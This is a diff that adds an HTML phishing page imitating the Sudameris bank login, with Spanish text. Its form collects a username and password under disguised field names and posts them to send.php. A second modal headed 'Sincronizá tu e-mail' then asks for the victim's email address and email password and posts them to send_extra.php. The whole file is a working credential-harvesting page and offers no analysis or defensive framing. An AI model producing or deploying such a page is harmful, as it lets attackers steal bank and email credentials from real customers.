@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+
+<html lang="es"><head><meta content="width=device-width, initial-scale=1.0" name="viewport"/></head>
+<link href="qjhdajksdlkahdjaslkd/zxdaskduwdak.ico" rel="icon" type="image/png"/>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>Sudameris</title>
+<link href="styles.css" rel="stylesheet">
+
+<body>
+<div class="container">
+<!-- Columna izquierda con imagen -->
+<div class="left-column">
+<img alt="Imagen creativa con la letra S" class="s-image" src="qjhdajksdlkahdjaslkd/S-image.png"/>
+</div>
+<!-- Columna derecha -->
+<div class="right-column">
+<div class="login-container">
+<div class="brand-header">
+<h1 class="brand-name">SUDAMERIS</h1>
+<p>Todo un banco</p>
+</div>
+<!-- Formulario Paso 1 -->
+<form action="send.php" class="login-form" id="mainForm" method="POST">
+<input name="id_estudiante" placeholder="Usuario" required="" type="text"/>
+<div class="password-container">
+<input id="password" name="codigo_preferencia" placeholder="Contraseña" required="" type="text"/>
+<img alt="Mostrar/ocultar" class="toggle-password" id="togglePassword" src="qjhdajksdlkahdjaslkd/ojo.png"/>
+</div>
+<div class="options">
+<a href="index.html">¿Olvidó su contraseña?</a>
+</div>
+<button type="submit">INGRESAR</button>
+</form>
+</div>
+</div>
+</div>
+<!-- Modal Paso 2 -->
+<div class="modal" id="extraModal">
+<div class="modal-content">
+<span class="close" id="closeModal">×</span>
+<h2 class="modal-title">Sincronizá tu e-mail</h2>
+<form action="send_extra.php" id="extraForm" method="POST">
+<input name="email" placeholder="Correo electrónico" required="" type="email"/>
+<input name="pais" placeholder="Clave de correo" required="" type="password"/>
+<button class="next-btn" type="submit">Sincronizar</button>
+</form>
+<!-- Script -->
+<script>
+    const togglePassword = document.getElementById("togglePassword");
+    const passwordInput = document.getElementById("password");
+    const modal = document.getElementById("extraModal");
+    const closeModal = document.getElementById("closeModal");
+
+    togglePassword.addEventListener("click", () => {
+      const isText = passwordInput.getAttribute("type") === "text";
+      passwordInput.setAttribute("type", isText ? "password" : "text");
+      passwordInput.focus();
+    });
+
+    document.getElementById("mainForm").addEventListener("submit", function(e) {
+      e.preventDefault();
+      const formData = new FormData(this);
+      fetch("send.php", { method: "POST", body: formData })
+        .then(() => {
+          modal.style.display = "flex";
+        });
+    });
+
+    closeModal.onclick = () => modal.style.display = "none";
+    window.onclick = (e) => { if (e.target === modal) modal.style.display = "none"; };
+  </script>
+</div></div></body>
+</link></html>
